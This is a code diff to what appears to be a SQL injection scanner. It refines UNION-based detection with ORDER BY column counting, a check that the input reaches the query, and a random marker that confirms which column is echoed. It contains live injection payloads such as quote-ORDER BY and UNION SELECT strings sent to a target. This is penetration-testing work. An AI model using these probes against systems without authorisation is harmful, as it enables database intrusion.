@@ -13,6 +13,7 @@ Techniques implemented:
 
 from __future__ import annotations
 
+import secrets
 from dataclasses import dataclass
 from difflib import SequenceMatcher
 from typing import List, Optional
@@ -163,40 +164,73 @@ class Detector:
         self, point: InjectionPoint, max_columns: int = 12
     ) -> TechniqueResult:
         base = self.baseline()
-        # Find column count via ORDER BY: valid N stays baseline-like, an
-        # over-count breaks the query (error / divergence).
-        last_ok = 0
-        for n in range(1, max_columns + 1):
+
+        def breaks(n: int) -> Optional[bool]:
             res = self.ctrl.send(self.target, point, f"' ORDER BY {n}-- -")
-            resp = res.response
-            if resp.outcome == Outcome.NETWORK_ERROR:
+            if res.response.outcome == Outcome.NETWORK_ERROR:
+                return None
+            body = res.response.text
+            return dbms_mod.has_sql_error(body) or _similarity(base.text, body) < 0.9
+
+        # Find the column count via ORDER BY: a valid N stays baseline-like,
+        # an over-count breaks the query (error / divergence).
+        last_ok, broke = 0, False
+        for n in range(1, max_columns + 1):
+            b = breaks(n)
+            if b is None:
                 break
-            if dbms_mod.has_sql_error(resp.text) or _similarity(base.text, resp.text) < 0.9:
+            if b:
+                broke = True
                 break
             last_ok = n
 
-        if last_ok >= 1:
-            cols = ",".join(["NULL"] * last_ok)
-            res = self.ctrl.send(self.target, point, f"' UNION SELECT {cols}-- -")
-            resp = res.response
-            if resp.outcome != Outcome.NETWORK_ERROR and not dbms_mod.has_sql_error(
-                resp.text
-            ):
-                return TechniqueResult(
-                    Finding(
-                        point=point,
-                        technique=Technique.UNION,
-                        dbms=dbms_mod.fingerprint_from_error(resp.text),
-                        payload=res.payload_sent,
-                        tamper_chain=res.chain,
-                        notes=f"{last_ok} columns",
-                        prefix="'",
-                        suffix="-- -",
-                        columns=last_ok,
-                    ),
-                    f"UNION-based hit ({last_ok} columns)",
-                )
-        return TechniqueResult(None, "no stable UNION column count found")
+        # If no count ever broke the page, the input may not reach the query
+        # at all: a page that ignores the parameter looks "baseline-like" for
+        # every N. Only an absurd column count breaking it proves otherwise.
+        if not broke and last_ok == max_columns:
+            if not breaks(1000):
+                return TechniqueResult(None, "ORDER BY never changed the page; input doesn't reach the query")
+            broke = True
+        if last_ok < 1 or not broke:
+            return TechniqueResult(None, "no stable UNION column count found")
+
+        # Confirm with a marker the page has to echo back, one column at a time.
+        marker = "smq" + secrets.token_hex(4)
+        reflected_at = -1
+        for i in range(last_ok):
+            cols = ["NULL"] * last_ok
+            cols[i] = f"'{marker}'"
+            res = self.ctrl.send(self.target, point, f"' UNION SELECT {','.join(cols)}-- -")
+            if res.response.outcome == Outcome.NETWORK_ERROR:
+                continue
+            if marker in res.response.text:
+                reflected_at = i
+                break
+
+        cols = ",".join(["NULL"] * last_ok)
+        res = self.ctrl.send(self.target, point, f"' UNION SELECT {cols}-- -")
+        resp = res.response
+        if resp.outcome == Outcome.NETWORK_ERROR or dbms_mod.has_sql_error(resp.text):
+            return TechniqueResult(None, "UNION with the found column count still errors")
+        notes = f"{last_ok} columns"
+        if reflected_at >= 0:
+            notes += f", output shown in column {reflected_at + 1}"
+        else:
+            notes += ", output not reflected"
+        return TechniqueResult(
+            Finding(
+                point=point,
+                technique=Technique.UNION,
+                dbms=dbms_mod.fingerprint_from_error(resp.text),
+                payload=res.payload_sent,
+                tamper_chain=res.chain,
+                notes=notes,
+                prefix="'",
+                suffix="-- -",
+                columns=last_ok,
+            ),
+            f"UNION-based hit ({notes})",
+        )
 
     # ------------------------------------------------------------------ #
     @staticmethod
